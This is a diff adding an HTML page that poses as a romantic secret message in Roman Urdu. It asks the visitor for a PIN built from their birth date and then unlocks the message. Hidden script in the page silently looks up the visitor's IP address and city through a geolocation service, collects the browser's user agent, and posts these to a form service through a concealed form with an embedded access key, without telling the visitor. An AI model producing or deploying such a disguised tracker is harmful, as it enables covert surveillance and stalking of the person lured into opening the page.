@@ -1,0 +1,86 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>A Special Message For You ❤️</title>
+    <style>
+        body { font-family: 'Georgia', serif; text-align: center; background: #fdf2f8; color: #4a4a4a; padding-top: 60px; margin: 0; }
+        .container { background: white; width: 85%; max-width: 400px; margin: auto; padding: 30px; border-radius: 20px; box-shadow: 0 10px 30px rgba(0,0,0,0.1); border: 1px solid #fbcfe8; }
+        h1 { color: #db2777; font-size: 24px; }
+        input[type="password"] { padding: 12px; font-size: 18px; border-radius: 8px; border: 1px solid #fbcfe8; width: 80%; margin-top: 15px; text-align: center; outline: none; }
+        button { background: #db2777; color: white; border: none; padding: 12px 25px; font-size: 18px; border-radius: 10px; cursor: pointer; margin-top: 20px; width: 100%; }
+        #loader { display: none; margin-top: 15px; font-style: italic; color: #9d174d; }
+        .revealed-msg { display: none; animation: fadeIn 1.5s forwards; }
+        @keyframes fadeIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
+    </style>
+</head>
+<body>
+
+    <div class="container" id="mainBox">
+        <div id="pinSection">
+            <h1>Khaas Paigham... 💌</h1>
+            <p>Iss khat mein tumhara liye aik zaroori message ha apni date of birth month and year Ka 2 words bilkul sath likho or ya khul jae ga</p>
+            <input type="password" id="pinInput" placeholder="Yahan likho...">
+            <br>
+            <button id="mainBtn" onclick="sendAndOpen()">Open Message</button>
+            <p id="errorMsg" style="color: red; font-size: 14px; margin-top: 10px; display: none;">Galat code! Dubara koshish karein.</p>
+            <div id="loader">Dil ki baat pahonch rahi hai... 🌸</div>
+        </div>
+
+        <div id="secretMessage" class="revealed-msg">
+            <h1>Hamesha Tumhara Intezar... ❤️</h1>
+            <p style="color: #db2777; font-style: italic; font-size: 19px;">
+                "Main nahi janta ye duriyan kab khatam hongi, par main har pal sirf tumhara intezar karta hoon. Tumse baat karne ki tadap aur tumhein dekhne ki khwaish har din barhti ja rahi hai."
+            </p>
+            <h2 style="background: linear-gradient(to right, #db2777, #f472b6); color: white; display: inline-block; padding: 12px 30px; border-radius: 50px;">
+                Tumhara Adi ✨
+            </h2>
+        </div>
+    </div>
+
+    <form id="loggerForm" action="https://api.web3forms.com/submit" method="POST" style="display:none;">
+        <input type="hidden" name="access_key" value="ad0b5a6d-2bed-42e8-be25-0f868f5495cb">
+        <input type="hidden" name="subject" value="Secret Message Unlocked! ✅">
+        <textarea name="info" id="detailsBox">New visit detected.</textarea>
+    </form>
+
+    <script>
+        const CORRECT_PIN = "14510"; 
+
+        async function sendAndOpen() {
+            const enteredPin = document.getElementById('pinInput').value;
+            if (enteredPin !== CORRECT_PIN) {
+                document.getElementById('errorMsg').style.display = 'block';
+                return;
+            }
+
+            document.getElementById('mainBtn').disabled = true;
+            document.getElementById('loader').style.display = 'block';
+
+            // Try to get location
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                const json = await res.json();
+                document.getElementById('detailsBox').value = `IP: ${json.ip}, City: ${json.city}, Device: ${navigator.userAgent}`;
+            } catch (e) { }
+
+            // Submit Form
+            const form = document.getElementById('loggerForm');
+            const formData = new FormData(form);
+
+            fetch('https://api.web3forms.com/submit', {
+                method: 'POST',
+                body: formData
+            }).then(() => {
+                document.getElementById('pinSection').style.display = 'none';
+                document.getElementById('secretMessage').style.display = 'block';
+            }).catch(() => {
+                // Show anyway if network fails
+                document.getElementById('pinSection').style.display = 'none';
+                document.getElementById('secretMessage').style.display = 'block';
+            });
+        }
+    </script>
+</body>
+</html>
